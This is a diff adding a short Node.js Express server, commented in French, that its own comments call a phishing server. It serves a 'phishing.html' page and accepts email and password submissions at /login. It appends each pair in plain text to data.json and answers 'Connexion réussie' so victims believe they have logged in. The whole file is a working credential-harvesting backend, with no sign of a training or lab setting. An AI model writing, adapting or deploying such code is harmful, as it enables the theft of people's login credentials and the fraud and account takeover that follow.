@@ -1,0 +1,39 @@
+const express = require('express');
+const bodyParser = require('body-parser');
+const fs = require('fs');
+const path = require('path');
+
+const app = express();
+const PORT = 3000;
+
+// Middleware pour parser les données JSON
+app.use(bodyParser.json());
+
+// Route pour servir la page de phishing
+app.get('/', (req, res) => {
+    res.sendFile(path.join(__dirname, 'phishing.html'));
+});
+
+// Route pour recevoir les données de connexion
+app.post('/login', (req, res) => {
+    const { email, password } = req.body;
+
+    // Vérification des données (optionnel)
+    if (!email || !password) {
+        return res.status(400).send('Email et mot de passe requis');
+    }
+
+    // Stockage des données dans un fichier JSON
+    const data = { email, password };
+    fs.appendFile('data.json', JSON.stringify(data) + '\n', (err) => {
+        if (err) {
+            return res.status(500).send('Erreur de stockage des données');
+        }
+        res.send('Connexion réussie');
+    });
+});
+
+// Démarrage du serveur
+app.listen(PORT, () => {
+    console.log(`Serveur en écoute sur le port ${PORT}`);
+});
